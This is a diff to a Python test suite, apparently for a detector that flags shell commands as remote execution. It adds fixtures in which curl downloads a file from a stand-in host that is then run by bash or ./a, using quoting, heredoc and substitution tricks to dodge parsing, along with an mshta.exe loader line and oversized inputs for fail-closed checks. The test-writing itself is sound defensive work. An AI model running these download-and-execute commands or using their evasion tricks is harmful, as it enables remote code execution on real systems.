@@ -440,6 +440,15 @@ _PAD = "a" * 600
         # A quote that does not open a string, judged from the line start.
         ('curl -o a [inert] ; echo " "http://x.example/t?q=1&A=1" )" bash a', "remote_execution"),
         ('curl -o a [inert] ; echo " "http://x.example/t?q=1&A=1" |" ./a', "remote_execution"),
+        # A quote carried from an earlier line, or an unknown state.
+        ('curl -o a [inert] ; echo "x\n "http://x.example/t?q=1&A=1" ./a', "remote_execution"),
+        ("curl -o a [inert] ; echo $'x' \"http://x.example/t?q=1&A=1\" ./a", "remote_execution"),
+        ('curl -o a [inert] ; cat <<E "http://x.example/t?q=1&A=1" ./a', "remote_execution"),
+        # A substitution target, and a target too long for the grammar.
+        ("curl -o a [inert] ; A=1 >$(echo f) ./a", "remote_execution"),
+        ("curl -o a [inert] ; >$(echo f) bash a", "remote_execution"),
+        ("curl -o a [inert] ; A=1 >" + "f" * 300 + " ./a", "remote_execution"),
+        ('curl -o a [inert] ; >"' + "f " * 150 + '" bash a', "remote_execution"),
         ("curl -o a \uff02http://x.example/?q=1&./a\uff02", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
@@ -657,6 +666,9 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "curl http://x.example/?" + "a=1&" * 20000,
         "curl " + '"http://x.example/?a=1&b=2" ' * 3000,
         "curl " + "'\\\"' http://x.example/?a=1&b=2 " * 2500,
+        "curl " + "; >" * 30000,
+        "curl " + '; >"' * 25000,
+        "curl " + "; a=1 >$(" * 10000,
         "base64 " * 7000 + ". -d " * 7000 + "|",
     ],
 )
